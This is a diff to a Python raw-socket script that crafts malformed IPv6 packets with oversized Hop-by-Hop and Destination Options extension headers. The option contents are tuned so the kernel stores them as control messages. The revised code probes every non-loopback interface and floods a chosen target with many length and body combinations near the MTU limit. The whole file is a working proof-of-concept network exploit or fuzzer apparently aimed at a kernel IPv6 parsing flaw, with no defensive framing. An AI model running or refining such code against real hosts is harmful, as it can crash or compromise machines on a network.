@@ -26,7 +26,8 @@ def build_packet(exts, payload=b''):
     # build ext chain first (need total payload len)
     ext_blob = b''
     n = len(exts)
-    for i, (nh_type, nh_len, body) in enumerate(exts):
+    for i, e in enumerate(exts):
+        nh_type, nh_len, body = e[0], e[1], e[2]
         nxt = exts[i + 1][0] if i + 1 < n else 17  # UDP
         total = (nh_len + 1) * 8
         hdr = bytes([nxt, nh_len]) + body
@@ -62,6 +63,33 @@ def ext_options_body(n, fill=0x41):
                 out += b'\x00' * (take - 2 - ln)
     return out[:n]
 
+def ext_body_mixed(n, fill=0x41):
+    """Router Alert(5,len2) + Jumbo(194,len4) first, then PadN fill.
+    Non-pad options are the ones kernel saves into cmsgs."""
+    head = bytes([5, 2, 0, 0, 194, 4]) + struct.pack('!I', 65535)
+    head = head[:10]
+    rest = n - len(head)
+    if rest <= 0:
+        return (head + b'\x00' * n)[:n]
+    return head + ext_options_body(rest, fill)
+
+def ext_body_zeros(n):
+    return b'\x00' * n  # all Pad1
+
+def ext_body_bigopt(n, fill=0x41):
+    """One big unknown option type 0x1e (skip action) len<=255 chunks."""
+    out = b''
+    while len(out) < n:
+        take = min(257, n - len(out))
+        if take < 2:
+            out += b'\x00' * take
+        else:
+            ln = min(255, take - 2)
+            out += bytes([0x1e, ln]) + bytes([fill]) * ln
+            if ln < take - 2:
+                out += b'\x00' * (take - 2 - ln)
+    return out[:n]
+
 import os
 TARGET = None
 IFACE_IDX = 0
@@ -81,53 +109,69 @@ def main():
         TARGET, s = TARGET.rsplit('%', 1)
         scope = int(s) if s.isdigit() else socket.if_nametoindex(s)
     elif iface:
-        scope = socket.if_nametoindex(iface)
-    # auto-detect: link-local needs scope
-    if TARGET.lower().startswith('fe80') and not scope:
-        for name in ('Wi-Fi', 'WiFi', 'Ethernet', 'eth0'):
-            try:
-                scope = socket.if_nametoindex(name)
-                if scope:
-                    break
-            except Exception:
-                pass
-
-    s = socket.socket(socket.AF_INET6, socket.SOCK_RAW, socket.IPPROTO_RAW)
-    hdrincl = getattr(socket, 'IPV6_HDRINCL', None)
-    if hdrincl is not None:
         try:
-            s.setsockopt(socket.IPPROTO_IPV6, hdrincl, 1)
+            scope = socket.if_nametoindex(iface)
         except OSError:
-            pass
-    dst = (TARGET, 0, 0, scope)
+            scope = 0
+    # probe every non-loopback interface; blast via each that accepts sendto
+    probes = []
+    for idx, name in socket.if_nameindex():
+        if idx == 0 or 'loop' in name.lower():
+            continue
+        try:
+            ps = socket.socket(socket.AF_INET6, socket.SOCK_DGRAM, 0)
+            ps.sendto(b'\x00' * 8, (TARGET, DPORT, 0, idx))
+            ps.close()
+            probes.append((idx, name))
+            print(f'iface ok: {name} idx={idx}')
+        except OSError as e:
+            print(f'iface skip: {name} idx={idx} err={e}')
+    if not probes:
+        print('no working interface')
+        sys.exit(1)
 
-    # ext header length bytes to try (total = (len+1)*8)
-    lens = [0, 1, 7, 31, 63, 127, 200, 255]
-    # header types: 0=HBH, 43=Routing, 60=DestOpts
+    socks = []
+    hdrincl = getattr(socket, 'IPV6_HDRINCL', None)
+    for idx, name in probes:
+        s = socket.socket(socket.AF_INET6, socket.SOCK_RAW, socket.IPPROTO_RAW)
+        if hdrincl is not None:
+            try:
+                s.setsockopt(socket.IPPROTO_IPV6, hdrincl, 1)
+            except OSError:
+                pass
+        socks.append((s, idx, name))
+
+    # ext header length bytes: packet must stay under MTU 1500.
+    # total = 40(ip6) + (L+1)*8(ext) + 8(udp) + payload(4)
+    # => L <= ~175. Focus 100..178 for max-size cmsgs.
+    lens = [0, 8, 16, 32, 48, 64, 80, 96, 112, 128, 144,
+            152, 160, 164, 168, 170, 172, 174, 176, 178]
     combos = []
-    for t in (0, 60, 43):
+    bodies = [ext_options_body, ext_body_mixed, ext_body_zeros, ext_body_bigopt]
+    for t in (0, 60):
         for L in lens:
             body_len = (L + 1) * 8 - 2
-            body = ext_options_body(body_len)
-            combos.append([(t, L, body)])
-    # chains: HBH+DestOpts+Routing stacked
-    for L in (63, 127, 255):
+            for bi, bf in enumerate(bodies):
+                combos.append([(t, L, bf(body_len), bi)])
+    # small chains with mixed body on first ext
+    for L in (8, 16, 32):
         combos.append([
-            (0, L, ext_options_body((L + 1) * 8 - 2)),
-            (60, L, ext_options_body((L + 1) * 8 - 2)),
+            (0, L, ext_body_mixed((L + 1) * 8 - 2)),
+            (60, L, ext_body_mixed((L + 1) * 8 - 2)),
             (43, min(L, 2), b'\x02\x00' + b'\x00' * (((min(L,2)+1)*8-2) - 2)),
         ])
 
-    print(f'target={TARGET} scope={scope} combos={len(combos)} count={count}')
+    print(f'target={TARGET} ifaces={[n for _, n, _ in [(i, n, i) for i, n in probes]]} combos={len(combos)} count={count}')
     n = 0
     for c in combos:
-        pkt = build_packet(c, b'A' * 16)
+        pkt = build_packet(c, b'A' * 4)
         for i in range(count // len(combos) + 1):
-            try:
-                s.sendto(pkt, dst)
-                n += 1
-            except OSError as e:
-                print('send err:', e)
+            for s, idx, name in socks:
+                try:
+                    s.sendto(pkt, (TARGET, 0, 0, idx))
+                    n += 1
+                except OSError as e:
+                    print(f'send err on {name}:', e)
             time.sleep(0.005)
         print(f'  sent type={c[0][0]} len={c[0][1]} total={len(pkt)}')
     print(f'done, {n} packets')
